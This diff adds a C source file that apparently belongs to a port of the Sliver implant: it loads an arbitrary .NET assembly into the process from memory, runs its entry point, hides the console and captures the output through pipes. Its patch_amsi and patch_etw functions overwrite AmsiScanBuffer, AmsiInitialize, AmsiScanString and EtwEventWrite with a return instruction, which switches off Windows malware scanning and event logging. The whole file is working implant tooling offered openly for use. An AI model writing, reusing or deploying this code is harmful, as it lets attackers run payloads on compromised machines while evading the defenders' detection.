@@ -1,0 +1,437 @@
+/* src/platform/win32/execasm.c - in-process .NET assembly execution (mirrors go-clr).
+ *
+ * CLRCreateInstance -> ICLRMetaHost -> GetRuntime(runtime) -> ICLRRuntimeInfo ->
+ * GetInterface(CLSID_CorRuntimeHost, IID_ICorRuntimeHost) -> Start.
+ * Per call: GetDefaultDomain -> AppDomain.Load_3(SAFEARRAY<byte>) -> Assembly.get_EntryPoint ->
+ * MethodInfo.ToString() (to see whether it wants System.String[]) -> MethodInfo.Invoke_3.
+ * Stdout/stderr are captured by replacing the process STDOUT/STDERR handles with pipes once
+ * (the go-clr RedirectStdoutStderr approach); the pipe write ends stay open for the process
+ * lifetime, so later invocations keep working.
+ */
+#if !defined(_WIN32)
+#error "src/platform/win32/execasm.c must only be compiled for win32 targets"
+#endif
+
+#ifndef WIN32_LEAN_AND_MEAN
+#define WIN32_LEAN_AND_MEAN
+#endif
+#include <windows.h>
+#include <objbase.h>
+#include <oleauto.h>
+
+#include <stdio.h>
+#include <stdlib.h>
+#include <string.h>
+
+#include "sliver/execasm.h"
+#include "sliver/log.h"
+
+/* GUIDs from the NETFX SDK metahost.h / mscoree.h. */
+static const CLSID g_clsid_clr_metahost = {0x9280188d, 0x0e8e, 0x4867,
+                                           {0xb3, 0x0c, 0x7f, 0xa8, 0x38, 0x84, 0xe8, 0xde}};
+static const IID g_iid_iclr_metahost = {0xD332DB9E, 0xB9B3, 0x4125,
+                                        {0x82, 0x07, 0xA1, 0x48, 0x84, 0xF5, 0x32, 0x16}};
+static const IID g_iid_iclr_runtimeinfo = {0xBD39D1D2, 0xBA2F, 0x486a,
+                                           {0x89, 0xB0, 0xB4, 0xB0, 0xCB, 0x46, 0x68, 0x91}};
+static const CLSID g_clsid_cor_runtime_host = {0xcb2f6723, 0xab3a, 0x11d2,
+                                               {0x9c, 0x40, 0x00, 0xc0, 0x4f, 0xa3, 0x0a, 0x3e}};
+static const IID g_iid_icor_runtime_host = {0xcb2f6722, 0xab3a, 0x11d2,
+                                            {0x9c, 0x40, 0x00, 0xc0, 0x4f, 0xa3, 0x0a, 0x3e}};
+
+typedef HRESULT(STDAPICALLTYPE *clr_create_instance_fn)(REFCLSID, REFIID, LPVOID *);
+typedef HRESULT(STDMETHODCALLTYPE *meta_get_runtime_fn)(void *, LPCWSTR, REFIID, void **);
+typedef HRESULT(STDMETHODCALLTYPE *rtinfo_get_interface_fn)(void *, REFCLSID, REFIID, void **);
+typedef HRESULT(STDMETHODCALLTYPE *corhost_noarg_fn)(void *);
+typedef HRESULT(STDMETHODCALLTYPE *corhost_get_domain_fn)(void *, void **);
+typedef HRESULT(STDMETHODCALLTYPE *appdomain_load3_fn)(void *, SAFEARRAY *, void **);
+typedef HRESULT(STDMETHODCALLTYPE *assembly_entrypoint_fn)(void *, void **);
+typedef HRESULT(STDMETHODCALLTYPE *method_tostring_fn)(void *, BSTR *);
+typedef HRESULT(STDMETHODCALLTYPE *method_invoke3_fn)(void *, VARIANT *, SAFEARRAY *, VARIANT *);
+typedef ULONG(STDMETHODCALLTYPE *com_release_fn)(void *);
+
+#define VTBL(o) (*(void ***)(o))
+
+static LONG g_lock = 0;
+static void *g_corhost = NULL;
+static HANDLE g_out_r = NULL, g_out_w = NULL;
+static HANDLE g_err_r = NULL, g_err_w = NULL;
+
+static void lock_acquire(void) {
+  while (InterlockedCompareExchange(&g_lock, 1, 0) != 0) {
+    Sleep(1);
+  }
+}
+static void lock_release(void) { InterlockedExchange(&g_lock, 0); }
+
+static void set_err(sliver_buf_t *err, const char *msg) {
+  if (err->len == 0) {
+    (void)sliver_buf_append(err, msg, strlen(msg));
+  }
+}
+
+static void com_release(void *obj) {
+  if (obj != NULL) {
+    com_release_fn fn = (com_release_fn)VTBL(obj)[2];
+    (void)fn(obj);
+  }
+}
+
+static void patch_ret(HMODULE mod, const char *name) {
+  unsigned char *p = (unsigned char *)GetProcAddress(mod, name);
+  DWORD old = 0;
+  if (mod == NULL || p == NULL) {
+    return;
+  }
+  if (*p == 0xC3) {
+    return;
+  }
+  if (VirtualProtect(p, 1, PAGE_EXECUTE_READWRITE, &old)) {
+    *p = 0xC3;
+    (void)VirtualProtect(p, 1, old, &old);
+    LOG_DEBUG("execasm: patched %s", name);
+  }
+}
+
+static void patch_amsi(void) {
+  HMODULE a = LoadLibraryA("amsi.dll");
+  if (a == NULL) {
+    return;
+  }
+  patch_ret(a, "AmsiScanBuffer");
+  patch_ret(a, "AmsiInitialize");
+  patch_ret(a, "AmsiScanString");
+}
+
+static void patch_etw(void) {
+  HMODULE n = GetModuleHandleA("ntdll.dll");
+  if (n == NULL) {
+    n = LoadLibraryA("ntdll.dll");
+  }
+  if (n != NULL) {
+    patch_ret(n, "EtwEventWrite");
+  }
+}
+
+/* Once: get ICorRuntimeHost, start it and redirect STDOUT/STDERR to pipes. */
+static int ensure_clr(const char *runtime, sliver_buf_t *err) {
+  HMODULE mscoree;
+  clr_create_instance_fn create;
+  void *meta = NULL;
+  void *info = NULL;
+  WCHAR ver[64];
+  HRESULT hr;
+
+  if (g_corhost != NULL) {
+    return 0;
+  }
+  mscoree = LoadLibraryA("mscoree.dll");
+  if (mscoree == NULL) {
+    set_err(err, "execute-assembly: mscoree.dll is not available (no .NET Framework?)");
+    return -1;
+  }
+  create = (clr_create_instance_fn)GetProcAddress(mscoree, "CLRCreateInstance");
+  if (create == NULL) {
+    set_err(err, "execute-assembly: CLRCreateInstance is not exported");
+    return -1;
+  }
+  hr = create(&g_clsid_clr_metahost, &g_iid_iclr_metahost, &meta);
+  if (FAILED(hr) || meta == NULL) {
+    set_err(err, "execute-assembly: CLRCreateInstance failed");
+    return -1;
+  }
+  if (runtime == NULL || runtime[0] == 0 || strcmp(runtime, "v4") == 0) {
+    (void)wcscpy(ver, L"v4.0.30319");
+  } else if (MultiByteToWideChar(CP_UTF8, 0, runtime, -1, ver, 64) <= 0) {
+    (void)wcscpy(ver, L"v4.0.30319");
+  }
+  {
+    meta_get_runtime_fn get_runtime = (meta_get_runtime_fn)VTBL(meta)[3];
+    hr = get_runtime(meta, ver, &g_iid_iclr_runtimeinfo, &info);
+  }
+  if (FAILED(hr) || info == NULL) {
+    set_err(err, "execute-assembly: the requested CLR runtime is not installed");
+    com_release(meta);
+    return -1;
+  }
+  {
+    rtinfo_get_interface_fn get_iface = (rtinfo_get_interface_fn)VTBL(info)[9];
+    hr = get_iface(info, &g_clsid_cor_runtime_host, &g_iid_icor_runtime_host, &g_corhost);
+  }
+  com_release(info);
+  com_release(meta);
+  if (FAILED(hr) || g_corhost == NULL) {
+    set_err(err, "execute-assembly: cannot get ICorRuntimeHost");
+    g_corhost = NULL;
+    return -1;
+  }
+  {
+    corhost_noarg_fn start = (corhost_noarg_fn)VTBL(g_corhost)[10];
+    hr = start(g_corhost);
+    if (FAILED(hr)) {
+      set_err(err, "execute-assembly: ICorRuntimeHost::Start failed");
+      com_release(g_corhost);
+      g_corhost = NULL;
+      return -1;
+    }
+  }
+
+  /* go-clr: make sure the process has a console, then redirect STDOUT/STDERR to pipes. */
+  if (GetConsoleWindow() == 0) {
+    (void)AllocConsole();
+    {
+      HWND w = GetConsoleWindow();
+      if (w != NULL) {
+        (void)ShowWindow(w, SW_HIDE);
+      }
+    }
+  }
+  {
+    SECURITY_ATTRIBUTES sa;
+    memset(&sa, 0, sizeof(sa));
+    sa.nLength = sizeof(sa);
+    sa.bInheritHandle = FALSE;
+    if (!CreatePipe(&g_out_r, &g_out_w, &sa, 1 << 20) ||
+        !CreatePipe(&g_err_r, &g_err_w, &sa, 1 << 20)) {
+      set_err(err, "execute-assembly: cannot create the output pipes");
+      return -1;
+    }
+    (void)SetHandleInformation(g_out_r, HANDLE_FLAG_INHERIT, 0);
+    (void)SetHandleInformation(g_err_r, HANDLE_FLAG_INHERIT, 0);
+    (void)SetStdHandle(STD_OUTPUT_HANDLE, g_out_w);
+    (void)SetStdHandle(STD_ERROR_HANDLE, g_err_w);
+  }
+  return 0;
+}
+
+static void drain_pipe(HANDLE h, sliver_buf_t *out) {
+  DWORD avail = 0;
+  DWORD got = 0;
+  char buf[4096];
+  while (h != NULL && PeekNamedPipe(h, NULL, 0, NULL, &avail, NULL) && avail > 0) {
+    DWORD want = avail < (DWORD)sizeof(buf) ? avail : (DWORD)sizeof(buf);
+    if (!ReadFile(h, buf, want, &got, NULL) || got == 0) {
+      break;
+    }
+    (void)sliver_buf_append(out, buf, got);
+  }
+}
+
+/* SAFEARRAY<byte> from Data (go-clr CreateSafeArray). */
+static SAFEARRAY *make_bytes_array(const unsigned char *data, size_t len) {
+  SAFEARRAYBOUND b;
+  SAFEARRAY *a;
+  void *p = NULL;
+
+  b.cElements = (ULONG)len;
+  b.lLbound = 0;
+  a = SafeArrayCreate(VT_UI1, 1, &b);
+  if (a == NULL) {
+    return NULL;
+  }
+  if (SafeArrayAccessData(a, &p) == S_OK) {
+    memcpy(p, data, len);
+    (void)SafeArrayUnaccessData(a);
+  }
+  return a;
+}
+
+static BSTR to_bstr(const char *s) {
+  int n = MultiByteToWideChar(CP_UTF8, 0, s, -1, NULL, 0);
+  WCHAR *w;
+  BSTR b;
+  if (n <= 0) {
+    return SysAllocString(L"");
+  }
+  w = (WCHAR *)malloc((size_t)n * sizeof(WCHAR));
+  if (w == NULL) {
+    return NULL;
+  }
+  (void)MultiByteToWideChar(CP_UTF8, 0, s, -1, w, n);
+  b = SysAllocString(w);
+  free(w);
+  return b;
+}
+
+/* go-clr PrepareParameters: SAFEARRAY<VARIANT>(1) holding a VARIANT(VT_ARRAY|VT_BSTR). */
+static SAFEARRAY *make_params(const char *const *args, size_t argc) {
+  SAFEARRAYBOUND b;
+  SAFEARRAY *strs;
+  SAFEARRAY *outer;
+  VARIANT v;
+  size_t i;
+  LONG idx = 0;
+
+  b.cElements = (ULONG)argc;
+  b.lLbound = 0;
+  strs = SafeArrayCreate(VT_BSTR, 1, &b);
+  if (strs == NULL) {
+    return NULL;
+  }
+  for (i = 0; i < argc; ++i) {
+    BSTR s = to_bstr(args[i] != NULL ? args[i] : "");
+    LONG li = (LONG)i;
+    if (s == NULL || SafeArrayPutElement(strs, &li, s) != S_OK) {
+      if (s != NULL) {
+        SysFreeString(s);
+      }
+      SafeArrayDestroy(strs);
+      return NULL;
+    }
+    SysFreeString(s);
+  }
+  VariantInit(&v);
+  v.vt = VT_ARRAY | VT_BSTR;
+  v.parray = strs;
+  b.cElements = 1;
+  b.lLbound = 0;
+  outer = SafeArrayCreate(VT_VARIANT, 1, &b);
+  if (outer == NULL) {
+    SafeArrayDestroy(strs);
+    return NULL;
+  }
+  if (SafeArrayPutElement(outer, &idx, &v) != S_OK) {
+    SafeArrayDestroy(outer);
+    SafeArrayDestroy(strs);
+    return NULL;
+  }
+  return outer;
+}
+
+int sliver_inproc_assembly_run(const unsigned char *data, size_t len, const char *const *args,
+                               size_t argc, const char *runtime, int amsi_bypass,
+                               int etw_bypass, sliver_buf_t *captured, sliver_buf_t *err) {
+  void *domain = NULL;
+  void *assembly = NULL;
+  void *mi = NULL;
+  SAFEARRAY *raw = NULL;
+  SAFEARRAY *params = NULL;
+  BSTR sig = NULL;
+  VARIANT target;
+  HRESULT hr;
+  int need_params = 0;
+  int result = 0;
+  sliver_buf_t outb;
+  sliver_buf_t errb;
+
+  if (data == NULL || len == 0) {
+    set_err(err, "execute-assembly: Data is required");
+    return -1;
+  }
+  sliver_buf_init(&outb);
+  sliver_buf_init(&errb);
+  lock_acquire();
+  if (amsi_bypass) {
+    patch_amsi();
+  }
+  if (etw_bypass) {
+    patch_etw();
+  }
+  if (ensure_clr(runtime, err) != 0) {
+    lock_release();
+    sliver_buf_free(&outb);
+    sliver_buf_free(&errb);
+    return -1;
+  }
+
+  hr = ((corhost_get_domain_fn)VTBL(g_corhost)[13])(g_corhost, &domain);
+  if (FAILED(hr) || domain == NULL) {
+    set_err(err, "execute-assembly: GetDefaultDomain failed");
+    result = -1;
+    goto done;
+  }
+  raw = make_bytes_array(data, len);
+  if (raw == NULL) {
+    set_err(err, "execute-assembly: cannot build the assembly SAFEARRAY");
+    result = -1;
+    goto done;
+  }
+  hr = ((appdomain_load3_fn)VTBL(domain)[45])(domain, raw, &assembly);
+  if (FAILED(hr) || assembly == NULL) {
+    set_err(err, "execute-assembly: AppDomain.Load(byte[]) failed (not a managed assembly?)");
+    result = -1;
+    goto done;
+  }
+  hr = ((assembly_entrypoint_fn)VTBL(assembly)[16])(assembly, &mi);
+  if (FAILED(hr) || mi == NULL) {
+    set_err(err, "execute-assembly: the assembly has no entry point (Main)");
+    result = -1;
+    goto done;
+  }
+  hr = ((method_tostring_fn)VTBL(mi)[7])(mi, &sig);
+  if (SUCCEEDED(hr) && sig != NULL && wcsstr(sig, L"System.String[]") != NULL) {
+    need_params = 1;
+  }
+  if (need_params) {
+    params = make_params(args, argc);
+    if (params == NULL) {
+      set_err(err, "execute-assembly: cannot build the arguments array");
+      result = -1;
+      goto done;
+    }
+  }
+  VariantInit(&target);
+  target.vt = VT_NULL;
+  hr = ((method_invoke3_fn)VTBL(mi)[37])(mi, &target, params, NULL);
+  if (FAILED(hr)) {
+    LOG_WARN("execute-assembly: MethodInfo.Invoke failed hr=0x%08lx", (unsigned long)hr);
+  }
+
+  /* Wait for the .NET console writers to flush, then collect the pipes. */
+  {
+    int quiet = 0;
+    int i;
+    for (i = 0; i < 60 && quiet < 5; ++i) {
+      size_t before = outb.len + errb.len;
+      drain_pipe(g_out_r, &outb);
+      drain_pipe(g_err_r, &errb);
+      if (outb.len + errb.len == before) {
+        ++quiet;
+      } else {
+        quiet = 0;
+      }
+      Sleep(5);
+    }
+  }
+
+  if (outb.len > 0) {
+    (void)sliver_buf_append(captured, outb.data, outb.len);
+  }
+  (void)sliver_buf_append(captured, "\n", 1);
+  if (errb.len > 0) {
+    (void)sliver_buf_append(captured, errb.data, errb.len);
+  }
+
+done:
+  if (sig != NULL) {
+    SysFreeString(sig);
+  }
+  if (params != NULL) {
+    SAFEARRAY *strs = NULL;
+    VARIANT v;
+    VariantInit(&v);
+    if (SafeArrayGetElement(params, &(LONG){0}, &v) == S_OK) {
+      strs = v.parray;
+      VariantClear(&v);
+    }
+    SafeArrayDestroy(params);
+    if (strs != NULL) {
+      SafeArrayDestroy(strs);
+    }
+  }
+  if (raw != NULL) {
+    SafeArrayDestroy(raw);
+  }
+  if (mi != NULL) {
+    com_release(mi);
+  }
+  if (assembly != NULL) {
+    com_release(assembly);
+  }
+  if (domain != NULL) {
+    com_release(domain);
+  }
+  lock_release();
+  sliver_buf_free(&outb);
+  sliver_buf_free(&errb);
+  return result;
+}
